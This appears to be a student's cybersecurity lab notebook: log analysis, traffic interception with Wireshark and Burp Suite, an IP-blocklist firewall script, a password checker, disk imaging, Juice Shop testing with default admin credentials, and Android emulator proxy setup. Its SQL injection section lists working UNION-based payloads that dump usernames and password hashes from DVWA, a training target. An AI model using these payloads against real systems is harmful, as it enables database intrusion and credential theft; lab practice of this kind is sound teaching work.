@@ -1,0 +1,212 @@
+Log File Analysis
+ 
+cd /var/log
+ls
+last
+journalctl | less
+journalctl | grep "Failed"
+journalctl | grep ssh
+journalctl | grep -i error
+cd /var/log/apache2
+ls
+sudo less access.log
+grep "404" /var/log/apache2/access.log
+less /var/log/dpkg.log
+sudo journalctl -f
+sudo apt install openssh-server –y
+sudo service ssh start
+ip a
+ssh fakeuser@localhost
+journalctl | grep "Failed password"
+journalctl | grep "Failed password" | awk '{print $11}'
+journalctl | grep "Failed password" | awk '{print $11}' | sort
+| uniq -c | sort -nr
+sudo lastb
+journalctl --since "10 minutes ago"
+
+
+Popular Websites
+sudo apt update
+sudo apt install nodejs npm –y
+sudo npm install -g nativefier
+nativefier https://web.whatsapp.com
+cd WhatsAppWeb-linux-x64
+./WhatsAppWeb
+Login in your WhatsApp web
+https://reports.exodus-privacy.eu.org go to this website
+Search for WhatsApp 
+Wireshark and eth()
+Start Capture 
+send msgs image and apply filters 
+tls dns 
+Open facebook and login 
+open burpsuite
+Configure Proxy
+	IP: 127.0.0.1
+	Port: 8080
+In browser:
+	Settings → Network → Manual Proxy
+Intercept on
+F12-> networks tab and analyze traffic
+
+Firewall
+# File name: firewall.py
+
+import requests
+import csv
+import subprocess
+
+# Download IP blocklist from Abuse.ch
+response = requests.get(
+    "https://feodotracker.abuse.ch/downloads/ipblocklist.csv"
+).text
+
+# Delete old firewall rule
+rule = 'netsh advfirewall firewall delete rule name="BadIP"'
+subprocess.run(["PowerShell", "-Command", rule])
+
+# Read CSV while skipping comment lines
+mycsv = csv.reader(
+    filter(lambda x: not x.startswith("#"), response.splitlines())
+)
+
+# Add firewall rule for each malicious IP
+for row in mycsv:
+    ip = row[1]
+
+    if ip != "dst_ip":
+        print("Added Rule to block:", ip)
+
+        rule = (
+            "netsh advfirewall firewall add rule "
+            "name='BadIP' Dir=Out Action=Block RemoteIP=" + ip
+        )
+
+        subprocess.run(["PowerShell", "-Command", rule])
+
+Password
+import re
+
+def check_password_strength(password):
+
+    if len(password) < 8:
+        return "Weak: Password must be at least 8 characters long."
+
+    if not any(char.isdigit() for char in password):
+        return "Weak: Password must include at least one number."
+
+    if not any(char.isupper() for char in password):
+        return "Weak: Password must include at least one uppercase letter."
+
+    if not any(char.islower() for char in password):
+        return "Weak: Password must include at least one lowercase letter."
+
+    if not re.search(r'[!@#$%^&*(),.?":{}|<>]', password):
+        return "Medium: Add special characters to make your password stronger."
+
+    return "Strong: Your password is secure!"
+
+
+def password_checker():
+
+    print("Welcome to the Password Strength Checker!")
+
+    while True:
+
+        password = input(
+            "\nEnter your password (or type 'exit' to quit): "
+        )
+
+        if password.lower() == "exit":
+            print(
+                "Thank you for using the Password Strength Checker! Goodbye!"
+            )
+            break
+
+        result = check_password_strength(password)
+        print(result)
+
+
+password_checker()
+
+Packet Sniffing
+python3 -m http.server 8080
+sudo tcpdump -i any -w capture.pcap port 8080
+
+
+SQL injection
+sudo apt update
+sudp apt install dvwa -y
+sudo service apache2 start
+sudo service mysql start
+sudo nano /etc/dvwa/config.inc.php
+$_DVWA['db_password'] = '';
+go to dvwa security low vulnerabilities sql injection
+1' OR '1'='1
+1' ORDER BY 1-- -
+1' ORDER BY 2-- -
+1' ORDER BY 3-- -
+1' UNION SELECT 1,2-- -
+1' UNION SELECT database(),2-- -
+1' UNION SELECT table_name,2
+FROM information_schema.tables
+WHERE table_schema=database()-- -
+1' UNION SELECT column_name,2
+FROM information_schema.columns
+WHERE table_name='users'-- -
+1' UNION SELECT user,password FROM users-- -
+
+Creating and Analysing Disk Images
+echo "Cybersecurity Lab Evidence" > evidence.txt
+ls
+lsblk
+sudo apt install dc3dd
+dd if=/dev/zero of=practice_disk.dd bs=1M count=100
+mkfs.ext4 practice_disk.dd
+ls -lh /home/kali/disk_image.dd
+cat /home/kali/acquisition.log
+sudo autopsy
+
+Testing Iot Security
+docker run -d -p 8090:3000 --name juiceshop bkimminich/juice-shop
+http://localhost:8090
+nmap -sV <target-ip> your windows ip
+login admin@juice-sh.op
+pass admin123
+network tab
+
+Android Studio
+1.	Install Android Studio.
+2.	Open AVD Manager.
+3.	Create a new Virtual Device.
+Step-1: Download  Android Studio->Create Virtual Device
+Select device pixel2 or9
+C:\Users\Admin>cd C:\Users\Admin\AppData\Local\Android\Sdk\emulator
+C:\Users\Admin\AppData\Local\Android\Sdk\emulator>emulator -list-avds
+Medium_Phone_API_36.1
+Pixel_2
+Pixel_9
+C:\Users\Admin\AppData\Local\Android\Sdk\emulator>emulator -avd Pixel_9 -http-proxy http://10.0.2.2:8080
+In AVD
+Settings-> Network and Internet-> internet->select icon  -> top right corner there is edit->advanced options -> proxy->Change proxy None->Manual->Hostname as 10.0.2.2 ->save
+Command Prompt2:
+C:\Users\Admin>cd C:\Users\Admin\AppData\Local\Android\Sdk\platform-tools
+C:\Users\Admin\AppData\Local\Android\Sdk\platform-tools>adb devices
+List of devices attached
+emulator-5554   device
+C:\Users\Admin\AppData\Local\Android\Sdk\platform-tools>adb shell settings put global http_proxy 10.0.2.2:8080
+C:\Users\Admin\AppData\Local\Android\Sdk\platform-tools>adb shell settings get global http_proxy
+10.0.2.2:8080
+Go procy->options/proxy settings->under Proxy Listeners->Edit->select All interfaces->ok
+Go proxy->intercept on
+in AVD type in chrome example.com and you can see burpsuit HTTP history
+Go procy->options/proxy settings->import/export CA certificate->Certificate in DER format->select file-> Downloads->give name as burpcer.der
+C:\Users\Admin\AppData\Local\Android\Sdk\platform-tools>adb push C:\Users\Admin\Downloads\burpcer.cer /sdcard/Download/
+To install Certificate in AVD
+Settings
+→ Security & privacy
+→ More security & privacy
+→ Encryption & credentials
+→ Install a certificate
+→ CA certificate
+In AVD we can see burpcer.der certificate
